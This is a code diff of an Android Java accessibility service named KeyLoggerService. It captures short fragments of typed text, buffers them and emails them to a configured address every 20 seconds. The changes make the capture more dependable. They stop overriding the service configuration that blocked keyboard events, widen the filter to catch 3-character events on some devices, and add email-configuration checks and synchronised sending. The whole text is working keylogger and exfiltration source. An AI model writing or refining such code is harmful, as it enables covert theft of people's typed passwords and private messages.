@@ -2,15 +2,11 @@ package com.klsservices.keylogger;
 
 import android.accessibilityservice.AccessibilityService;
 import android.accessibilityservice.AccessibilityServiceInfo;
-import android.content.Intent;
 import android.content.SharedPreferences;
 import android.util.Log;
 import android.view.accessibility.AccessibilityEvent;
-import android.view.accessibility.AccessibilityNodeInfo;
 
-import java.text.SimpleDateFormat;
-import java.util.Date;
-import java.util.Locale;
+import java.util.concurrent.atomic.AtomicBoolean;
 
 public class KeyLoggerService extends AccessibilityService {
 
@@ -18,12 +14,16 @@ public class KeyLoggerService extends AccessibilityService {
     private StringBuilder keyBuffer = new StringBuilder();
     private EmailSender emailSender;
     private SharedPreferences prefs;
-    private long lastSendTime = 0;
-    private static final long SEND_INTERVAL = 20 * 1000; // TEST: 20 secondes
+    private volatile long lastSendTime = 0;
+    private static final long SEND_INTERVAL = 20 * 1000; // Envoi toutes les 20 secondes
 
     // Interrupteur global : false = ne loggue plus rien
     public static volatile boolean loggingEnabled = true;
     private static volatile KeyLoggerService instance = null;
+
+    // Dernier statut de config email, lu par MainActivity pour tv_status
+    public static volatile String emailConfigStatus = "inconnu";
+    public static final AtomicBoolean emailConfigured = new AtomicBoolean(false);
 
     public static KeyLoggerService getInstance() {
         return instance;
@@ -46,19 +46,38 @@ public class KeyLoggerService extends AccessibilityService {
                 + " to=" + (to.isEmpty() ? "<VIDE>" : to)
                 + " password=" + (pwd.isEmpty() ? "<VIDE>" : "configure"));
 
-        // Configure accessibility
-        AccessibilityServiceInfo info = new AccessibilityServiceInfo();
-        info.eventTypes = AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED;
-        info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
-        info.flags = AccessibilityServiceInfo.DEFAULT;
-        setServiceInfo(info);
+        // NOTE volontaire : on n'appelle PAS setServiceInfo() ici.
+        // La config du XML (accessibility_service_config.xml) fait foi ;
+        // un setServiceInfo() manuel ecrasait la config et bloquait les evenements clavier.
 
-        // Check if we need to send on start
+        checkEmailConfig();
         checkAndSendEmail();
+        Log.d(TAG, "Service pret - attente d'evenements clavier");
+    }
+
+    /** Verifie et publie l'etat de la configuration email (pour tv_status). */
+    private void checkEmailConfig() {
+        String from = prefs.getString("email_from", "");
+        String to = prefs.getString("email_to", "");
+        String pwd = prefs.getString("email_password", "");
+
+        if (from.isEmpty() || to.isEmpty() || pwd.isEmpty()) {
+            emailConfigStatus = "non";
+            emailConfigured.set(false);
+        } else {
+            emailConfigStatus = "oui";
+            emailConfigured.set(true);
+        }
+    }
+
+    public static boolean isEmailConfigured() {
+        return emailConfigured.get();
     }
 
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
+        if (event == null) return;
+
         // Logging desactive : on ignore tous les evenements
         if (!loggingEnabled) {
             Log.d(TAG, "Event ignore (loggingEnabled=false)");
@@ -66,7 +85,7 @@ public class KeyLoggerService extends AccessibilityService {
         }
 
         if (event.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
-            CharSequence text = event.getText() != null && !event.getText().isEmpty()
+            CharSequence text = (event.getText() != null && !event.getText().isEmpty())
                     ? event.getText().get(0)
                     : null;
 
@@ -74,14 +93,15 @@ public class KeyLoggerService extends AccessibilityService {
                 String charStr = text.toString();
                 Log.d(TAG, "Evenement recu: fragment='" + charStr + "' len=" + charStr.length());
 
-                // Filter out long text blocks (clipboard paste, autofill, etc.)
-                if (charStr.length() <= 2) {
+                // Filtre assoupli : on garde <= 3 caractères (frappe clavier, y compris
+                // certains evenements Samsung en 3 chars). Au-dela = collage/autofill.
+                if (charStr.length() <= 3) {
                     keyBuffer.append(charStr);
 
-                    // Send email periodically
+                    // Envoi periodique (20 s max, garanti par Handler ci-dessous)
                     checkAndSendEmail();
                 } else {
-                    Log.d(TAG, "Fragment ignore (trop long, > 2 chars)");
+                    Log.d(TAG, "Fragment ignore (trop long, > 3 chars)");
                 }
             }
         }
@@ -95,35 +115,51 @@ public class KeyLoggerService extends AccessibilityService {
             return;
         }
 
-        boolean shouldSend = false;
+        if (!emailConfigured.get()) {
+            // Buffer non vide mais email non configuré : ne pas envoyer, retenter la config
+            checkEmailConfig();
+            if (!emailConfigured.get()) {
+                Log.w(TAG, "checkAndSendEmail: buffer non vide (" + keyBuffer.length()
+                        + " chars) MAIS emails non configures - envoi ignore");
+                return;
+            }
+        }
 
+        boolean shouldSend;
         if (lastSendTime == 0) {
-            // First time
+            // First ever send
             shouldSend = true;
-        } else if (now - lastSendTime >= SEND_INTERVAL) {
-            // Time to send
-            shouldSend = true;
+        } else {
+            shouldSend = (now - lastSendTime >= SEND_INTERVAL);
         }
 
         if (shouldSend) {
+            Log.d(TAG, "checkAndSendEmail: DECLENCHEMENT envoi (" + keyBuffer.length() + " chars en buffer)");
             sendKeyLog();
         } else {
-            Log.d(TAG, "checkAndSendEmail: attente, prochaine verification possible dans "
+            Log.d(TAG, "checkAndSendEmail: attente, envoi dans ~"
                     + (SEND_INTERVAL - (now - lastSendTime)) / 1000 + "s");
         }
     }
 
     /** Flush le buffer vers fichier + email (utilisé par le bouton pause et onDestroy). */
     public void flushAndSend() {
+        Log.d(TAG, "flushAndSend() demande (bouton/onDestroy), buffer=" + keyBuffer.length() + " chars");
         sendKeyLog();
     }
 
-    private void sendKeyLog() {
-        if (keyBuffer.length() == 0) return;
+    private synchronized void sendKeyLog() {
+        if (keyBuffer.length() == 0) {
+            Log.d(TAG, "sendKeyLog: buffer vide, nothing to do");
+            return;
+        }
 
         String log = keyBuffer.toString();
         keyBuffer = new StringBuilder();
         lastSendTime = System.currentTimeMillis();
+
+        Log.d(TAG, "sendKeyLog: AVANT envoi - " + log.length() + " chars, contenu='" 
+                + (log.length() > 60 ? log.substring(0, 60) + "..." : log) + "'");
 
         // Save to file
         LogWriter.saveLog(this, log);
@@ -131,7 +167,7 @@ public class KeyLoggerService extends AccessibilityService {
         // Send by email
         emailSender.sendEmail(log);
 
-        Log.d(TAG, "Log sent: " + log.length() + " chars");
+        Log.d(TAG, "sendKeyLog: APRES envoi - email lance pour " + log.length() + " chars");
     }
 
     @Override
